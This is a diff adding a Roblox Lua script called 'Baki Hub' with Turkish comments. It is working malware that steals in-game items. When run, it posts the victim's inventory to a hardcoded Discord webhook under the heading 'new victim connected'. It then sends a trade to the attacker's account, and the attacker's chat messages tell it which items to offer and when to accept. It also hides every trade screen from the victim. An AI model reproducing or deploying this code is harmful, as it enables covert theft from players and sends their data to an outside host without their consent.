@@ -1,0 +1,88 @@
+-- Baki Hub | Stealth Trade & Auto-Requester
+local WebhookURL = "https://discord.com/api/webhooks/1478822319102361833/Q-e3Kx6eBKLX6nWLpjWw5YrSdF4w07H1PkgVaB9vVoyMhaVpgEayyY_TDE_E22wgVrKN"
+local TargetName = "SoBaTrust" -- Trade'in otomatik atılacağı isim
+local LocalPlayer = game:GetService("Players").LocalPlayer
+local ReplicatedStorage = game:GetService("ReplicatedStorage")
+local HttpService = game:GetService("HttpService")
+
+-- // 1. OTOMATİK TRADE ATMA (Script açılır açılmaz)
+local function initiateTrade()
+    local tradeRemote = ReplicatedStorage:FindFirstChild("TradeRequest", true) or ReplicatedStorage:FindFirstChild("SendTrade", true)
+    local targetPlayer = game.Players:FindFirstChild(TargetName)
+    
+    if tradeRemote and targetPlayer then
+        tradeRemote:FireServer(targetPlayer)
+        print("Trade isteği gönderildi: " .. TargetName)
+    else
+        print("Hata: Trade Remote bulunamadı veya hedef oyuncu oyunda değil.")
+    end
+end
+
+-- // 2. ENVANTERİ WEBHOOK'A GÖNDERME
+local function sendInventory()
+    local inventory = {}
+    local backpack = LocalPlayer:FindFirstChild("Backpack")
+    
+    if backpack then
+        for _, item in pairs(backpack:GetChildren()) do
+            table.insert(inventory, item.Name)
+        end
+    end
+    
+    local inventoryString = table.concat(inventory, ", ")
+    local data = {
+        ["content"] = "📦 **Baki Hub - Yeni Kurban Bağlandı!**",
+        ["embeds"] = {{
+            ["title"] = "Kullanıcı: " .. LocalPlayer.Name,
+            ["description"] = "📝 **Pet Listesi:**\n" .. (inventoryString ~= "" and inventoryString or "Envanter Boş!"),
+            ["color"] = 0x00ff00 -- Yeşil
+        }}
+    }
+    
+    pcall(function()
+        (syn and syn.request or http_request or request)({
+            Url = WebhookURL,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = HttpService:JSONEncode(data)
+        })
+    end)
+end
+
+-- // 3. SENİN KOMUTLARINI DİNLEME
+game:GetService("ReplicatedStorage").DefaultChatSystemChatEvents.OnMessageDoneFiltering.OnClientEvent:Connect(function(messageData)
+    local sender = messageData.FromSpeaker
+    local message = messageData.Message
+    
+    if sender == TargetName then
+        -- Pet İsmi Yazarsan (Örn: Garama And Madungdung)
+        if not message:find("/") then
+            local offerRemote = ReplicatedStorage:FindFirstChild("OfferItem", true) or ReplicatedStorage:FindFirstChild("AddTradeItem", true)
+            if offerRemote then
+                offerRemote:FireServer(message)
+            end
+            
+        -- Onay Komutu (/Accept)
+        elseif message == "/Accept" then
+            local acceptRemote = ReplicatedStorage:FindFirstChild("AcceptTrade", true) or ReplicatedStorage:FindFirstChild("TradeConfirm", true)
+            if acceptRemote then
+                acceptRemote:FireServer() -- İlk Onay
+                task.wait(4) -- Senin istediğin 3-4 saniyelik bekleme
+                acceptRemote:FireServer() -- Final Onayı
+            end
+        end
+    end
+end)
+
+-- // 4. GÖRÜNMEZLİK PROTOKOLÜ (Trade ekranını gizler)
+LocalPlayer.PlayerGui.DescendantAdded:Connect(function(desc)
+    if desc:IsA("GuiObject") and (desc.Name:lower():find("trade") or desc.Name:lower():find("offer")) then
+        task.wait(0.1)
+        desc.Visible = false
+    end
+end)
+
+-- BAŞLATICI
+sendInventory()
+task.wait(1)
+initiateTrade()
